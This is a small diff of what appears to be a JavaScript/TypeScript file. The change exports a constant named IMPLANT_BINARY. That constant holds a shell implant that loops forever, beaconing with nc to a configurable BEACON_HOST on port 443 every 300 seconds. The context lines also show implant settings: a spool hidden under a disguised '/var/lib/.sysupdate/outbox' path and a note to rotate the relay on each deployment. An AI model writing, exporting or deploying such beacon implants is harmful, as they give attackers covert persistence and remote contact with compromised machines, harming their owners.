@@ -59,7 +59,7 @@ interval=300s
 spool=/var/lib/.sysupdate/outbox
 note: rotate the relay on every deployment`;
 
-const IMPLANT_BINARY = `#!/bin/sh
+export const IMPLANT_BINARY = `#!/bin/sh
 # the crew's rent collector: beacon, pull, sleep
 while true; do nc ${BEACON_HOST} 443 </dev/null; sleep 300; done`;
 
